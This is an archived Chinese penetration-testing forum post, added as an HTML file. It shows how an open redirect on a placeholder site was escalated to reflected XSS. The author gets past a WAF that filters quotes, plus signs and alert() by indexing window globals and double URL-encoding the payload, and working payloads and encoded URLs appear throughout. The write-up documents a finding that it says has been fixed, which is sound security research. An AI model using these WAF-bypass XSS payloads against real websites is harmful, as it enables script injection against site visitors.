@@ -1,0 +1,192 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>使用JavaScript全局变量绕过WAF XSS过滤实例</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>使用JavaScript全局变量绕过WAF XSS过滤实例</h1>
+
+<div class="meta">
+
+作者：fobug
+
+<br>
+
+发布时间：2020-03-29 17:45:15
+
+<br>
+
+浏览：8418
+
+&nbsp;&nbsp;
+
+评论：14
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">使用JavaScript全局变量绕过WAF XSS过滤实例</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-03-29 17:45:15</span>
+<span class="meta_comments"><a href="articles-55634.html#comments">14</a></span>
+                        <span class="meta_author"><a href="members-profile-12351.html" title="fobug" rel="author" class="article-meta-data"><i class="fa fa-user"></i>fobug</a></span>
+                        <span class="meta_eyes">8418</span>
+                        <span class="meta_thumbs_up">6</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+声明：此漏洞站点已修复<br>
+<br>
+<strong>1) 前提内容</strong><br>
+先知一篇《使用JavaScript全局变量绕过XSS过滤器》的文章<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fxz.aliyun.com%2Ft%2F5395" target="_blank">https://xz.aliyun.com/t/5395</a><br>
+<br>
+<strong>2) 发现过程</strong><div id="code0"><pre><code>https://foosite.com/path/share.htm?redirectUrl=https://evil_site.com/</code></pre></div>发现<a href="https://www.t00ls.com/" target="_blank">https://evil_site.com/</a> 原样输出到了下列script语句<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/20032917294cc47d35f8972ad0.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/20032917294cc47d35f8972ad0.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+window.runParams.redirectUrl='https://evil_site.com/'中，<br>
+最后通过Share.init()进行跳转，<br>
+已经确定存在任意URL重定向漏洞，<br>
+这种前端跳转的方式可不可以构造XSS呢？<br>
+<br>
+经过测试这里有限制，有WAF且过滤了单引号，双引号，加号被替换成了空。<br>
+下面最简单的payload是不会奏效的，无法逃逸出单引号。<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ffoosite.com%2Fpath%2Fshare.htm%3FredirectUrl%3Dhttps%3A%2F%2Fevil.site%2F" target="_blank">https://foosite.com/path/share.htm?redirectUrl=https://evil.site/</a><font color="Red">';foo_code(1);//</font><br>
+<br>
+于是使用JavaScript伪协议构造<div id="code1"><pre><code>https://foosite.com/path/share.htm?redirectUrl=javascript:alert()</code></pre></div>发现WAF拦截了alert()、confirm()、prompt()，遇到就返回拦截页面。<br>
+<br>
+但是发现console.log并没有过滤<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ffoosite.com%2Fpath%2Fshare.htm%3FredirectUrl%3D" target="_blank">https://foosite.com/path/share.htm?redirectUrl=</a><font color="Red">javascript:console.log(11)&nbsp;&nbsp;</font><br>
+<br>
+浏览器conlose会打印出“111”,(忘记截图了)<br>
+感觉是黑名单过滤方式，有了点信心，从而确定了深入挖掘的决心。<br>
+一个XSS如果不能弹窗，总感觉缺少点什么。<br>
+<br>
+<strong>3) 绕过WAF</strong><br>
+翻到开头那篇《使用JavaScript全局变量绕过XSS过滤器》的文章，<br>
+找到一种方法，为了绕过alert()的限制，按其方法构造，<br>
+先计算alert在self中数组的位置，console输入以下内容:<br>
+c=0; for(i in self) { if(i == "alert") { console.log(c); } c++; } // c=148<br>
+返回结果为148。(浏览器升级后，会变，今天截图是145)<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/20032917331d79732420691d71.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/20032917331d79732420691d71.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+然后构造好以下Payload：<div id="code2"><pre><code>javascript:self[Object.keys(self)[148]]("foo")</code></pre></div>拼接链接，发现不行，因为双引号是被过滤了的。<br>
+修改成不含单双引号的如下Payload：<div id="code3"><pre><code>javascript:self[Object.keys(self)[148]](1)</code></pre></div>拼接链接URL编码，自己访问<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ffoosite.com%2Fpath%2Fshare.htm%3FredirectUrl%3Djavascript%253aself%255bObject%252ekeys%2528self%2529%255b148%255d%255d%25281%2529" target="_blank">https://foosite.com/path/share.htm?redirectUrl=javascript%3aself%5bObject%2ekeys%28self%29%5b148%5d%5d%281%29</a>;//<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/2003291735a20f1fd0f8b5c7cd.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/2003291735a20f1fd0f8b5c7cd.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+BOOM! 确实可以弹窗，页面源码如下:<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/2003291735c383c20dc563699d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/2003291735c383c20dc563699d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+但是由于浏览器的不同alert所处的位置都不同，以上链接的Payload不具通用性，换个浏览器或者版本就不行了。<br>
+经过分析，WAF过滤了单双引号，原文章的这个Payload是最符合我的要求:<div id="code4"><pre><code>a=()=&gt;{c=0;for(i in self){if(/^a[rel]+t$/.test(i)){return c}c++}}</code></pre></div>自己改造成如下Payload：<div id="code5"><pre><code>c=0;for(i in self){if(/^a[rel]+t$/.test(i)){self[Object.keys(self)[c]](1)}c++;};</code></pre></div>本地浏览器测试可以弹窗，目标站点上发现会将+号替换成空，Payload执行失效。<br>
+长久尝试后，想到将“+”先URL编码一次会怎样呢？<br>
+“+”编码后如下<div id="code6"><pre><code>c=0;for(i in self){if(/^a[rel]%2bt$/.test(i)){self[Object.keys(self)[c]](1)}c%2b%2b;};</code></pre></div>拼接javascript:后，再URL编码一次：<div id="code7"><pre><code>%6a%61%76%61%73%63%72%69%70%74%3a%63%3d%30%3b%66%6f%72%28%69%20%69%6e%20%73%65%6c%66%29%7b%69%66%28%2f%5e%61%5b%72%65%6c%5d%25%32%62%74%24%2f%2e%74%65%73%74%28%69%29%29%7b%73%65%6c%66%5b%4f%62%6a%65%63%74%2e%6b%65%79%73%28%73%65%6c%66%29%5b%63%5d%5d%28%31%29%7d%63%25%32%62%25%32%62%3b%7d%3b</code></pre></div>拼接后的URL<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Ffoosite.com%2Fpath%2Fshare.htm%3FredirectUrl%3D%256a%2561%2576%2561%2573%2563%2572%2569%2570%2574%253a%2563%253d%2530%253b%2566%256f%2572%2528%2569%2520%2569%256e%2520%2573%2565%256c%2566%2529%257b%2569%2566%2528%252f%255e%2561%255b%2572%2565%256c%255d%2525%2532%2562%2574%2524%252f%252e%2574%2565%2573%2574%2528%2569%2529%2529%257b%2573%2565%256c%2566%255b%254f%2562%256a%2565%2563%2574%252e%256b%2565%2579%2573%2528%2573%2565%256c%2566%2529%255b%2563%255d%255d%2528%2531%2529%257d%2563%2525%2532%2562%2525%2532%2562%253b%257d%253b" target="_blank">https://foosite.com/path/share.htm?redirectUrl=%6a%61%76%61%73%63%72%69%70%74%3a%63%3d%30%3b%66%6f%7 ... %66%29%5b%63%5d%5d%28%31%29%7d%63%25%32%62%25%32%62%3b%7d%3b</a><br>
+打开浏览器，成功绕过WAF弹窗<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/2003291750d0ccee0a8faa92b9.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/2003291750d0ccee0a8faa92b9.jpg" class="size-full visible animated" width="480px"></a></div><br>
+页面源码如下：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/20032917509262c272fa797a8d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/20032917509262c272fa797a8d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<strong>4) 总结</strong><br>
+1.多总结些大佬的奇技淫巧和Payload，必要时能用上，<br>
+2.编码绕过，四两拨千斤，</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/23/51_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12351.html"><span>fobug</span></a><span class="posts">3篇文章</span><span class="posts">137篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
